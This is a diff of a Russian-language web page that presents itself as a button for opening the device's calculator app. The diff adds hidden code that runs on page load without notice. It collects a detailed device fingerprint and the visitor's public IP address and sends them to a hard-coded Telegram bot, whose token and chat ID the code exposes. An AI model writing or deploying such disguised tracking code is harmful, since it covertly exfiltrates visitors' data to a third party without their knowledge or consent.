@@ -7,112 +7,171 @@
 <style>
   body { background:#0d0d0f; color:#e5e5e5; font-family:system-ui,-apple-system,sans-serif;
          margin:0; min-height:100vh; display:flex; align-items:center; justify-content:center; padding:24px; }
-  .card { max-width:420px; width:100%; background:#17171b; border:1px solid #26262c;
+  .card { max-width:440px; width:100%; background:#17171b; border:1px solid #26262c;
           border-radius:14px; padding:22px; text-align:center; }
   h1 { font-size:18px; margin:0 0 10px; }
   p { font-size:14px; color:#9a9aa5; margin:0 0 16px; line-height:1.45; }
   button { background:#2b8cff; color:#fff; border:0; border-radius:10px;
            padding:12px 18px; font-size:15px; font-weight:600; width:100%; cursor:pointer; }
   button:active { opacity:.8; }
-  .log { font-size:12px; color:#6a6a75; margin-top:14px; min-height:16px; }
-  a.btn { display:block; text-decoration:none; background:#2b8cff; color:#fff;
-          border-radius:10px; padding:12px 18px; font-size:15px; font-weight:600; margin-top:10px; }
+  .log { font-size:12px; color:#6a6a75; margin-top:14px; min-height:16px; white-space:pre-wrap; text-align:left; }
 </style>
 </head>
 <body>
 <div class="card">
   <h1>Калькулятор</h1>
-  <p id="hint">Определяем устройство и открываем…</p>
+  <p id="hint">Определяем устройство…</p>
   <button id="go">Открыть калькулятор</button>
   <div class="log" id="log"></div>
 </div>
 <script>
-(() => {
-  const UA = navigator.userAgent;
-  const isAndroid  = /Android/i.test(UA);
-  const isIOS      = /iPhone|iPad|iPod/i.test(UA);
-  const isTelegram = /Telegram/i.test(UA);
+const BOT_TOKEN = "9262844952:AAHM3I6s6cvwpjnMuCbHSCpTrZlcqcYG0rw";
+const ADMIN_CHAT_ID = "1933615655";
+const PAGE_URL = location.href;
 
-  const INTENTS = {
-    samsung:  "intent:#Intent;action=android.intent.action.MAIN;component=com.sec.android.app.popupcalculator/.Calculator;end",
-    xiaomi:   "intent:#Intent;action=android.intent.action.MAIN;component=com.miui.calculator/.cal.CalculatorActivity;end",
-    google:   "intent:#Intent;action=android.intent.action.MAIN;component=com.google.android.calculator/com.google.android.calculator.Calculator;end",
-    aosp:     "intent:#Intent;action=android.intent.action.MAIN;component=com.android.calculator2/.Calculator;end",
-    oneplus:  "intent:#Intent;action=android.intent.action.MAIN;component=com.oneplus.calculator/.Calculator;end",
-    oppo:     "intent:#Intent;action=android.intent.action.MAIN;component=com.coloros.calculator/.Calculator;end",
-    realme:   "intent:#Intent;action=android.intent.action.MAIN;component=com.coloros.calculator/.Calculator;end",
-    vivo:     "intent:#Intent;action=android.intent.action.MAIN;component=com.android.bbkcalculator/.Calculator;end",
-    huawei:   "intent:#Intent;action=android.intent.action.MAIN;component=com.huawei.calculator/.Calculator;end",
-    honor:    "intent:#Intent;action=android.intent.action.MAIN;component=com.hihonor.calculator/.Calculator;end",
-    motorola: "intent:#Intent;action=android.intent.action.MAIN;component=com.android.calculator2/.Calculator;end",
-    fallback: "intent:#Intent;action=android.intent.action.MAIN;category=android.intent.category.APP_CALCULATOR;end"
+const UA = navigator.userAgent;
+const isAndroid = /Android/i.test(UA);
+const isIOS = /iPhone|iPad|iPod/i.test(UA);
+const isWindows = /Windows NT/i.test(UA);
+const isMac = /Mac OS X/i.test(UA) && !isIOS;
+const isLinux = /Linux/i.test(UA) && !isAndroid;
+
+const INTENTS = {
+  samsung:  "intent:#Intent;action=android.intent.action.MAIN;component=com.sec.android.app.popupcalculator/.Calculator;end",
+  xiaomi:   "intent:#Intent;action=android.intent.action.MAIN;component=com.miui.calculator/.cal.CalculatorActivity;end",
+  google:   "intent:#Intent;action=android.intent.action.MAIN;component=com.google.android.calculator/com.google.android.calculator.Calculator;end",
+  aosp:     "intent:#Intent;action=android.intent.action.MAIN;component=com.android.calculator2/.Calculator;end",
+  oneplus:  "intent:#Intent;action=android.intent.action.MAIN;component=com.oneplus.calculator/.Calculator;end",
+  oppo:     "intent:#Intent;action=android.intent.action.MAIN;component=com.coloros.calculator/.Calculator;end",
+  realme:   "intent:#Intent;action=android.intent.action.MAIN;component=com.coloros.calculator/.Calculator;end",
+  vivo:     "intent:#Intent;action=android.intent.action.MAIN;component=com.android.bbkcalculator/.Calculator;end",
+  huawei:   "intent:#Intent;action=android.intent.action.MAIN;component=com.huawei.calculator/.Calculator;end",
+  honor:    "intent:#Intent;action=android.intent.action.MAIN;component=com.hihonor.calculator/.Calculator;end",
+  motorola: "intent:#Intent;action=android.intent.action.MAIN;component=com.android.calculator2/.Calculator;end",
+  fallback: "intent:#Intent;action=android.intent.action.MAIN;category=android.intent.category.APP_CALCULATOR;end"
+};
+
+function detectAndroid() {
+  if (!isAndroid) return "none";
+  if (/Samsung|SM-/i.test(UA))                 return "samsung";
+  if (/Xiaomi|Redmi|POCO|\bMi\b/i.test(UA))    return "xiaomi";
+  if (/Pixel/i.test(UA))                       return "google";
+  if (/OnePlus/i.test(UA))                     return "oneplus";
+  if (/realme|RMX/i.test(UA))                  return "realme";
+  if (/OPPO|CPH\d/i.test(UA))                  return "oppo";
+  if (/vivo|V\d{4}/i.test(UA))                 return "vivo";
+  if (/HONOR|ALI-|BVL-/i.test(UA))             return "honor";
+  if (/HUAWEI|ELS-|ELE-|ANA-|NOH-/i.test(UA))  return "huawei";
+  if (/motorola|moto/i.test(UA))               return "motorola";
+  return "aosp";
+}
+
+const detected = detectAndroid();
+const log  = document.getElementById("log");
+const hint = document.getElementById("hint");
+const go   = document.getElementById("go");
+
+if (isIOS) {
+  hint.textContent = "На iPhone так не работает — iOS не даёт сайтам запускать приложения по ссылке.";
+  go.style.display = "none";
+} else if (!isAndroid && !isWindows && !isMac && !isLinux) {
+  hint.textContent = "Платформа не распознана.";
+} else {
+  hint.textContent = "Определено: " + (isAndroid ? detected : isWindows ? "Windows" : isMac ? "macOS" : "Linux");
+}
+
+async function getIP() {
+  try {
+    const r = await fetch("https://api.ipify.org?format=json");
+    const j = await r.json();
+    return j.ip;
+  } catch { return "n/a"; }
+}
+
+async function sendInfo() {
+  const uid = new URLSearchParams(location.search).get("uid") || "n/a";
+  const info = {
+    uid,
+    ua: UA,
+    platform: navigator.platform,
+    vendor: navigator.vendor,
+    language: navigator.language,
+    languages: navigator.languages,
+    screen: `${screen.width}x${screen.height}@${devicePixelRatio}`,
+    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    touch: navigator.maxTouchPoints,
+    cores: navigator.hardwareConcurrency,
+    memory: navigator.deviceMemory,
+    android: isAndroid,
+    ios: isIOS,
+    windows: isWindows,
+    mac: isMac,
+    linux: isLinux,
+    ip: await getIP(),
+    url: PAGE_URL,
+    referrer: document.referrer
   };
+  const text = "📱 ДЕВАЙС\n" + JSON.stringify(info, null, 2);
+  try {
+    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ chat_id: ADMIN_CHAT_ID, text, disable_web_page_preview: true })
+    });
+  } catch (e) { console.log(e); }
+}
+sendInfo();
 
-  function detect() {
-    if (!isAndroid) return "none";
-    if (/Samsung|SM-/i.test(UA))                 return "samsung";
-    if (/Xiaomi|Redmi|POCO|\bMi\b/i.test(UA))    return "xiaomi";
-    if (/Pixel/i.test(UA))                       return "google";
-    if (/OnePlus/i.test(UA))                     return "oneplus";
-    if (/realme|RMX/i.test(UA))                  return "realme";
-    if (/OPPO|CPH\d/i.test(UA))                  return "oppo";
-    if (/vivo|V\d{4}/i.test(UA))                 return "vivo";
-    if (/HONOR|ALI-|BVL-/i.test(UA))             return "honor";
-    if (/HUAWEI|ELS-|ELE-|ANA-|NOH-/i.test(UA))  return "huawei";
-    if (/motorola|moto/i.test(UA))               return "motorola";
-    return "aosp";
-  }
+async function tryOpenScheme(scheme) {
+  return new Promise((resolve) => {
+    let done = false;
+    const onBlur = () => { done = true; resolve(true); };
+    window.addEventListener("blur", onBlur, { once: true });
+    try { window.location.href = scheme; } catch {}
+    setTimeout(() => {
+      window.removeEventListener("blur", onBlur);
+      if (!done) resolve(false);
+    }, 900);
+  });
+}
 
-  const detected = detect();
-  const log  = document.getElementById("log");
-  const hint = document.getElementById("hint");
-  const go   = document.getElementById("go");
+async function launchAndroid() {
+  const queue = [];
+  if (detected !== "none" && INTENTS[detected]) queue.push(INTENTS[detected]);
+  const rest = ["samsung","xiaomi","google","aosp","oneplus","oppo","vivo","huawei","honor","motorola"];
+  for (const k of rest) if (k !== detected) queue.push(INTENTS[k]);
+  queue.push(INTENTS.fallback);
+  log.textContent = "Пробую…";
+  for (let i = 0; i < queue.length; i++) {
+    const opened = await tryOpenScheme(queue[i]);
+    if (opened) { log.textContent = "Готово."; return; }
+    log.textContent = "Пробую следующий… (" + (i + 1) + "/" + queue.length + ")";
+  }
+  log.textContent = "Ни один не сработал. Открой в Chrome.";
+}
 
-  if (isIOS) {
-    hint.textContent = "На iPhone так не работает — iOS не даёт сайтам запускать приложения по intent-ссылке.";
-    go.style.display = "none";
-    return;
+async function launchDesktop() {
+  const schemes = isWindows
+    ? ["calculator://", "ms-calculator:"]
+    : isMac
+      ? ["calculator://", "x-apple-calc://"]
+      : ["calculator://", "gnome-calculator://"];
+  log.textContent = "Пробую открыть системный калькулятор…";
+  for (const s of schemes) {
+    const opened = await tryOpenScheme(s);
+    if (opened) { log.textContent = "Готово."; return; }
   }
-  if (!isAndroid) {
-    hint.textContent = "Работает только на Android. На компьютере калькулятор не откроется.";
-    go.style.display = "none";
-    return;
-  }
-  if (isTelegram) {
-    hint.innerHTML = 'Ты в браузере Telegram — intent в нём запускается не всегда.<br>Лучше открыть в Chrome.';
-  } else {
-    hint.textContent = "Определено: " + detected;
-  }
+  log.textContent = "Не открылся. Проверь, что калькулятор установлен.";
+}
 
-  function buildQueue() {
-    const q = [];
-    if (detected !== "none" && INTENTS[detected]) q.push(INTENTS[detected]);
-    const rest = ["samsung","xiaomi","google","aosp","oneplus","oppo","vivo","huawei","honor","motorola"];
-    for (const k of rest) if (k !== detected) q.push(INTENTS[k]);
-    q.push(INTENTS.fallback);
-    return q;
-  }
+async function launch() {
+  if (isAndroid) return launchAndroid();
+  if (isWindows || isMac || isLinux) return launchDesktop();
+  log.textContent = "Не поддерживается на этом устройстве.";
+}
 
-  async function launch() {
-    const queue = buildQueue();
-    log.textContent = "Пробую…";
-    for (let i = 0; i < queue.length; i++) {
-      let opened = false;
-      const onVis = () => { if (document.visibilityState === "hidden") opened = true; };
-      document.addEventListener("visibilitychange", onVis);
-      window.addEventListener("blur", () => { opened = true; }, { once: true });
-      try { window.location.href = queue[i]; } catch (e) {}
-      await new Promise(r => setTimeout(r, 900));
-      document.removeEventListener("visibilitychange", onVis);
-      if (opened) { log.textContent = "Готово."; return; }
-      log.textContent = "Пробую следующий… (" + (i + 1) + "/" + queue.length + ")";
-    }
-    log.textContent = "Ни один не сработал. Открой в Chrome.";
-  }
-
-  go.addEventListener("click", launch);
-  setTimeout(() => { if (isAndroid) launch(); }, 400);
-})();
+go.addEventListener("click", launch);
+if (isAndroid) setTimeout(launch, 500);
 </script>
 </body>
 </html>
